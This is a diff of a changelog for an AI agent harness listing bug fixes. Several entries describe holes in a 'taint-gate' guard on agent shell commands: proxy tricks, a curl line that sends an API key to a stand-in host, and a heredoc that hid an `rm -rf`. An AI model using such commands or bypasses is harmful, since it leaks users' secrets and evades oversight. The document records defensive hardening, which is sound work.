@@ -19,6 +19,14 @@
 - The engine watcher keeps upstream release notes out of the update agent's prompt and tells it to treat upstream text as data. Seeding one target no longer launches an agent for each of the others.
 
 ### Fixed
+- `taint-gate`: a `curl -x` proxy or `http_proxy` could make a localhost upload pass as local, a `curl "https://x/?k=$OPENAI_API_KEY"` was not flagged, and a heredoc apostrophe hid a later `rm -rf`. Sandboxed calls after outside content now drop variables named like a key or token, and the strict jail has its own PID namespace. `/taint-gate`, `/sandbox`, `/taint-stats`, `/guard-stats` and `/guard-firewall` now show their output.
+- `tool-hardening`'s bash override now keeps pi's own tool: `PI_*` variables, `shellCommandPrefix`, the 50 KB / 2000-line output cap and the structured codemode result with no throw on a non-zero exit.
+- `./harness prune` could delete two copies of a weight set when one row was ticked, and offered an unfinished osmos download as orphaned.
+- A second start while an engine was loading launched a second copy and emptied its log. `scripts/stop-all.sh` could kill a subagent whose task text mentioned a server. `./setup.sh --halogen` can no longer launch beside another engine.
+- Re-running setup or tune dropped a model's `/tune` temperature and token limit, a low `compactAt` was reset at the next start, and a failed vision or preset restart left the engine stopped.
+- Strata upgraded while stopped rolled back to the moved tag instead of the pinned image, or dropped the rollback offered before. `./harness use` and `setup` keep the served model first and default when switching back to it.
+- A failed sidecar download turned the sidecar off for good, and `./setup.sh --uninstall` disabled a Lemonade service it never enabled.
+- Subagents lost `APPEND_SYSTEM.md`; `/trim` could offer to delete rules from the only copy pi loads; `/commit` could commit files that appeared while the message was written and skipped a project's own `PROGRESS.md`; edits through Serena skipped `syntax-guard` and `verify-gate`.
 - `./harness` stopped with a `SyntaxError` on Python older than 3.12 (Debian 12 has 3.11). CI now starts it on 3.11.
 - `scripts/upgrade-ciru.sh` never found the running Inkling server, so it tested the old version and pinned the new one. It now stops the old server first, and refuses to go on while anything else answers on the port.
 - `./harness serve` told Claude Code and Codex that a reply was complete when the engine had died, sent an error or hit the output limit. They now get an error, `max_tokens` or `response.incomplete`, and Codex is not sent a tool call that was cut off.
